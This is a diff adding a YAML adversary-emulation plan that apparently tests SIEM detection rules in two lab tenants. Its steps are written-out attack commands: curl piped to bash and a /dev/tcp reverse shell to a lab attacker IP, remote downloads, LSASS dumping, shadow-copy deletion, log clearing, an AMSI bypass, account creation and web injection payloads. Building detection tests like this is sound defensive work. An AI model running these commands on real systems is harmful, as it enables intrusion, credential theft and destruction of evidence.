@@ -1,0 +1,316 @@
+# Adversary emulation plan — Phase 6
+#
+# Each step runs one safe, ATT&CK-mapped action on a tenant endpoint and names the
+# detection rule that must fire. Commands are lab-safe: download/transfer/reverse-shell
+# steps trigger on process creation (the command line is logged), so they fire even when
+# the attacker sink (attacker_ip) is unreachable — no live payload, no real exfiltration.
+#
+# reliability:
+#   high   - fires on command execution alone, no special lab state needed
+#   medium - needs a specific telemetry source or lab state (ScriptBlock logging, an SPN,
+#            a domain account) that may need setup
+#   low    - needs tooling/exploit not installed by default (real LSASS dump, Office, webshell)
+version: 1
+
+# ATTACK-zone sink (planned KALI02). Only a destination string; reachability not required.
+attacker_ip: 10.20.40.10
+
+tenants:
+  lotus:
+    windows_host: 10.21.10.21   # LR-WS01 (domain-joined Win11)
+    dc_host: 10.21.10.10        # LR-DC01
+    splunk_index: lotus_*
+    elastic_namespace: lotus
+  mekong:
+    web_host: 10.22.10.10       # MK-WEB01 (nginx -> Juice Shop, Sysmon for Linux)
+    splunk_index: mekong_*
+    elastic_namespace: mekong
+
+steps:
+  # ---------------- Lotus Retail (Windows / Active Directory) ----------------
+  - id: lotus-encoded-powershell
+    technique: [T1059.001, T1027.010]
+    name: PowerShell launched with encoded command
+    tenant: lotus
+    platform: windows
+    runner: labps            # scripts/labps.py -> windows_host
+    command: 'powershell.exe -EncodedCommand dwBoAG8AYQBtAGkA'
+    expected_rule: proc_creation_win_powershell_encoded_command
+    reliability: high
+    note: base64 (UTF-16LE) of "whoami"; also the obfuscation technique T1027.010
+
+  - id: lotus-wmic-process-create
+    technique: [T1047]
+    name: Process creation via WMIC
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'wmic.exe process call create "calc.exe"'
+    expected_rule: proc_creation_win_wmic_process_call_create
+    reliability: high
+
+  - id: lotus-schtasks-persistence
+    technique: [T1053.005]
+    name: Scheduled task created from command line
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'schtasks.exe /create /tn LabPersistEmu /tr "powershell.exe -w hidden -c whoami" /sc onlogon /f'
+    expected_rule: proc_creation_win_schtasks_persistence
+    reliability: high
+    cleanup: 'schtasks.exe /delete /tn LabPersistEmu /f'
+
+  - id: lotus-bitsadmin-download
+    technique: [T1197]
+    name: File download via bitsadmin
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'bitsadmin.exe /transfer labemu /download http://10.20.40.10/update.bin C:\Users\Public\update.bin'
+    expected_rule: proc_creation_win_bitsadmin_download
+    reliability: high
+
+  - id: lotus-regsvr32-scriptlet
+    technique: [T1218.010]
+    name: Regsvr32 loading a remote scriptlet
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'regsvr32.exe /s /n /u /i:http://10.20.40.10/evil.sct scrobj.dll'
+    expected_rule: proc_creation_win_regsvr32_remote_scriptlet
+    reliability: high
+
+  - id: lotus-certutil-download
+    technique: [T1105]
+    name: Certutil used to download a file
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'certutil.exe -urlcache -split -f http://10.20.40.10/payload.exe payload.exe'
+    expected_rule: proc_creation_win_certutil_download
+    reliability: high
+
+  - id: lotus-sharphound-collection
+    technique: [T1087.002]
+    name: SharpHound / BloodHound collection (simulated command line)
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'cmd.exe /c echo Invoke-BloodHound -CollectionMethod All'
+    expected_rule: proc_creation_win_sharphound_collection
+    reliability: high
+    note: simulation — triggers on the SharpHound/BloodHound command line without the real binary
+
+  - id: lotus-shadow-copy-deletion
+    technique: [T1490]
+    name: Shadow copies deleted
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'vssadmin.exe delete shadows /all /quiet'
+    expected_rule: proc_creation_win_shadow_copy_deletion
+    reliability: high
+    note: lab endpoint has no shadow copies; command still logs
+
+  - id: lotus-run-key-persistence
+    technique: [T1547.001]
+    name: Run key persistence to a user-writable path
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'reg.exe add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v LabEmu /d "powershell.exe -w hidden -c whoami" /f'
+    expected_rule: registry_set_win_run_key_suspicious_path
+    reliability: medium
+    note: needs Sysmon registry-set events (EventID 13)
+    cleanup: 'reg.exe delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v LabEmu /f'
+
+  - id: lotus-net-user-add
+    technique: [T1136.001]
+    name: Local account created and added to admin group
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'net.exe user labattacker P@ssw0rd-Emu-123 /add & net.exe localgroup administrators labattacker /add'
+    expected_rule: proc_creation_win_net_user_or_group_add
+    reliability: high
+    cleanup: 'net.exe user labattacker /delete'
+
+  - id: lotus-mimikatz-commandline
+    technique: [T1003.001]
+    name: Mimikatz command-line arguments (simulated)
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'cmd.exe /c echo sekurlsa::logonpasswords'
+    expected_rule: proc_creation_win_mimikatz_commandline
+    reliability: high
+    note: simulation — triggers on the mimikatz command string without running mimikatz
+
+  - id: lotus-amsi-bypass
+    technique: [T1685]
+    name: PowerShell AMSI bypass in script block
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: >-
+      powershell.exe -c "$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils');$f=$a.GetField('amsiInitFailed','NonPublic,Static');'AmsiUtils amsiInitFailed reference'"
+    expected_rule: posh_ps_amsi_bypass
+    reliability: medium
+    note: needs PowerShell ScriptBlock logging (EventID 4104)
+
+  - id: lotus-kerberoasting-rc4
+    technique: [T1558.003]
+    name: Kerberoasting - RC4 service ticket requested
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: >-
+      powershell.exe -c "Add-Type -AssemblyName System.IdentityModel; New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList 'MSSQLSvc/lr-dc01.lotus.internal:1433'"
+    expected_rule: win_security_kerberoasting_rc4_service_ticket
+    reliability: medium
+    note: needs an SPN registered on a domain account (sets up 4769 with RC4 0x17)
+
+  - id: lotus-privileged-group-add
+    technique: [T1098]
+    name: Member added to a privileged domain group
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'net.exe group "Domain Admins" labattacker /add /domain'
+    expected_rule: win_security_privileged_group_member_added
+    reliability: medium
+    note: run while domain-joined; generates Security 4728 on the DC
+    cleanup: 'net.exe group "Domain Admins" labattacker /delete /domain'
+
+  - id: lotus-audit-log-cleared
+    technique: [T1685.005]
+    name: Security event log cleared
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'wevtutil.exe cl Security'
+    expected_rule: win_security_audit_log_cleared
+    reliability: high
+    note: RUN LAST on this host — clears the Security log (generates 1102 then a fresh log)
+
+  # ---------------- Mekong Logistics (web / Linux) ----------------
+  - id: mekong-sqli
+    technique: [T1190]
+    name: SQL injection patterns in web request
+    tenant: mekong
+    platform: web
+    runner: http
+    command: "GET /rest/products/search?q=' or 1=1--"
+    expected_rule: web_sqli_patterns
+    reliability: high
+
+  - id: mekong-path-traversal
+    technique: [T1190]
+    name: Path traversal attempt in web request
+    tenant: mekong
+    platform: web
+    runner: http
+    command: 'GET /ftp?file=../../../../etc/passwd'
+    expected_rule: web_path_traversal
+    reliability: high
+
+  - id: mekong-scanner-ua
+    technique: [T1595.002]
+    name: Known attack-tool User-Agent
+    tenant: mekong
+    platform: web
+    runner: http
+    command: 'GET / | User-Agent: sqlmap/1.7#stable'
+    expected_rule: web_scanner_user_agent
+    reliability: high
+
+  - id: mekong-os-command-injection
+    technique: [T1190]
+    name: OS command injection patterns in web request
+    tenant: mekong
+    platform: web
+    runner: http
+    command: 'GET /api/ping?host=127.0.0.1;whoami'
+    expected_rule: web_os_command_injection
+    reliability: high
+
+  - id: mekong-download-pipe-shell
+    technique: [T1059.004]
+    name: Remote payload piped to a shell
+    tenant: mekong
+    platform: linux
+    runner: labssh
+    command: 'curl -fsSL http://10.20.40.10/stage.sh | bash'
+    expected_rule: proc_creation_lnx_download_pipe_shell
+    reliability: high
+    note: triggers on the process command line; fetch may fail harmlessly
+
+  - id: mekong-reverse-shell
+    technique: [T1059.004]
+    name: Linux reverse-shell command line
+    tenant: mekong
+    platform: linux
+    runner: labssh
+    command: 'bash -c "bash -i >& /dev/tcp/10.20.40.10/4444 0>&1" &'
+    expected_rule: proc_creation_lnx_reverse_shell
+    reliability: high
+    note: no listener on the sink; the connection fails but the command line is logged
+
+  - id: mekong-shadow-file-access
+    technique: [T1003.008]
+    name: Read of /etc/shadow via a command-line tool
+    tenant: mekong
+    platform: linux
+    runner: labssh
+    command: 'cat /etc/shadow'
+    expected_rule: proc_creation_lnx_shadow_file_access
+    reliability: high
+
+  # ---------------- Optional (need tooling/state not installed by default) ----------------
+  - id: lotus-lsass-access
+    technique: [T1003.001]
+    name: Suspicious process access to LSASS memory
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 0 C:\Users\Public\lsass.dmp full'
+    expected_rule: proc_access_win_lsass_credential_dump
+    reliability: low
+    enabled: false
+    note: needs admin + real LSASS access (Sysmon EventID 10); off by default
+
+  - id: lotus-asrep-roasting
+    technique: [T1558.004]
+    name: AS-REP roasting - TGT without pre-authentication
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'powershell.exe -c "Get-ADUser -Filter {DoesNotRequirePreAuth -eq $true}"'
+    expected_rule: win_security_asrep_roasting
+    reliability: low
+    enabled: false
+    note: needs a domain account with pre-auth disabled to generate 4768 without pre-auth
+
+  - id: lotus-office-spawns-shell
+    technique: [T1566.001]
+    name: Office application spawns a script interpreter
+    tenant: lotus
+    platform: windows
+    runner: labps
+    command: 'winword.exe (macro spawning cmd.exe)'
+    expected_rule: proc_creation_win_office_spawns_shell
+    reliability: low
+    enabled: false
+    note: needs Microsoft Office installed; not part of the lab image
+
+  - id: mekong-webapp-spawns-shell
+    technique: [T1505.003]
+    name: Web application process spawns a shell
+    tenant: mekong
+    platform: linux
+    runner: labssh
+    command: '(exploit Juice Shop so node spawns /bin/sh)'
+    expected_rule: proc_creation_lnx_webapp_spawns_shell
+    reliability: low
+    enabled: false
+    note: needs a working RCE/webshell on the app so the parent is node/nginx
